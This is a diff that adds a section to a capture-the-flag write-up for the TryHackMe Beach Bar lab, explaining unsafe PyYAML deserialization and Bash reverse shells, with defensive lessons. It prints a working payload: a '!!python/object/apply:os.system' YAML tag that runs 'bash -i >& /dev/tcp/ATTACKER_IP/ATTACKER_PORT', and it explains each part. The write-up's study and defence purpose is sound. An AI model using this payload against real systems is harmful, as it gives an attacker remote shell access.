@@ -162,3 +162,48 @@ yaml.safe_load(data)
 - Monitor service processes and investigate unexpected root-owned applications.
 
 **Scope reminder:** These enumeration and testing steps were performed in the authorised TryHackMe Beach Bar environment.
+
+
+## 9. Related concept: Python YAML command execution and Bash reverse shells
+
+I also studied this example of a Python-specific YAML tag:
+
+```yaml
+!!python/object/apply:os.system
+- "bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/ATTACKER_PORT 0>&1'"
+```
+
+This is an educational example for an authorised lab. Replace the placeholders only in a controlled environment. It is a separate concept I reviewed; I have **not** confirmed that this exact payload was used to exploit Beach Bar.
+
+### How it works
+
+1. **`!!python/object/apply:os.system`** — A PyYAML Python-specific tag that can request a function call during deserialization. With an unsafe loader, it can invoke `os.system()`. This is why untrusted YAML must not be loaded with unsafe Python object constructors.
+2. **`bash -c '...'`** — Starts Bash and tells it to execute the command string that follows.
+3. **`bash -i`** — Requests an interactive Bash shell.
+4. **`/dev/tcp/ATTACKER_IP/ATTACKER_PORT`** — A Bash redirection feature that attempts to open a TCP connection to the specified host and port. It is not an ordinary file on disk.
+5. **`>&`** — Redirects standard output (file descriptor 1) and standard error (file descriptor 2) to the TCP connection.
+6. **`0>&1`** — Redirects standard input (file descriptor 0) to the same destination as standard output, so input and output can travel over the connection.
+
+### File descriptors refresher
+
+| File descriptor | Name | Purpose |
+|---|---|---|
+| `0` | stdin | Input to the process |
+| `1` | stdout | Normal output |
+| `2` | stderr | Error output |
+
+### Reverse shell vs bind shell
+
+- **Reverse shell:** The target machine initiates an outbound connection to the listener controlled by the tester.
+- **Bind shell:** The target machine opens a listening port, and the tester connects to that port.
+
+The example above is a reverse-shell pattern because the Bash process on the target initiates the TCP connection to the supplied address and port.
+
+### Defensive lessons
+
+- Use `yaml.safe_load()` for untrusted YAML data. Avoid unsafe loaders that can construct arbitrary Python objects.
+- Keep Python packages and application dependencies updated.
+- Restrict unnecessary outbound network connections and monitor unusual processes and network activity.
+- Run applications with least privilege; command execution in a privileged process can have serious consequences.
+
+**Important:** The YAML tag and reverse-shell command are two parts of the example: unsafe deserialization can trigger the function call, and the shell command is what `os.system()` is asked to execute. The payload only works if the application actually uses a vulnerable unsafe loader and the network path permits the connection.
